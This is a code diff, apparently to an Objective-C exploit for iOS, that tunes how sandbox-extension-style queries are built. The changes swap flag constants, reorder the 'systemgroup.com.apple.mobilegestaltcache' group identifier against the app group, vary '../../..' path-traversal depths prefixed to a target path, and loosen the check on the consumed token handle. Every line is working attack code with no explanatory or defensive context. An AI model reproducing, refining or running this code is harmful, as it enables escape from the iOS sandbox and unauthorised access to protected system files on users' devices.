@@ -204,7 +204,7 @@ static NSString *gGood = nil;
 
     uint64_t fl[2];
     if (gFlag) { fl[0] = gFlag; fl[1] = gFlag; }
-    else { fl[0] = 0x0000000800000000ULL; fl[1] = 0x0000008000000000ULL; }
+    else { fl[0] = 0x0000008000000000ULL; fl[1] = 0x0000000800000000ULL; }
     uint64_t pts[4] = { 3, 0, 1, 2 };
 
     BOOL ok = NO;
@@ -278,15 +278,15 @@ static NSString *gGood = nil;
     for (int v = 0; v < 2 && !ok; v++) {
         void *q = create();
         if (!q) break;
-        const char *ident = (v == 0) ? [group UTF8String] : "systemgroup.com.apple.mobilegestaltcache";
-        setclass(q, (v == 0) ? 7 : 13);
+        const char *ident = (v == 0) ? "systemgroup.com.apple.mobilegestaltcache" : [group UTF8String];
+        setclass(q, (v == 0) ? 13 : 7);
         void *i1 = screate(ident);
         if (i1) setgroups(q, i1);
         setpart(q, 3);
-        NSString *dots = (v == 0) ? @"../../../../../../../../.." : @"../../../../../../../..";
+        NSString *dots = (v == 0) ? @"../../../../../../../.." : @"../../../../../../../../..";
         NSString *dom = [dots stringByAppendingString:target];
         setdom(q, [dom UTF8String]);
-        setflags(q, (v == 0) ? 0x0000000800000000ULL : 0x0000008000000000ULL);
+        setflags(q, (v == 0) ? 0x0000008000000000ULL : 0x0000000800000000ULL);
         errno = 0;
         void *res = single(q);
         int qe = errno;
@@ -300,7 +300,7 @@ static NSString *gGood = nil;
                 errno = 0;
                 int64_t h = consume(tok);
                 int ce = errno;
-                if (h < 0) {
+                if (h <= 0) {
                     [dg appendFormat:@" bc%d=%lld/%d", v, h, ce];
                 } else {
                     if (gHandle >= 0) {
@@ -343,6 +343,7 @@ static NSString *gGood = nil;
             void *g1 = screate([group UTF8String]);
             if (g1) setgroups(q, g1);
             if (setpart) setpart(q, 0);
+            if (setfl) setfl(q, 0x100000000ULL);
             errno = 0;
             void *obj = single(q);
             int qe = errno;
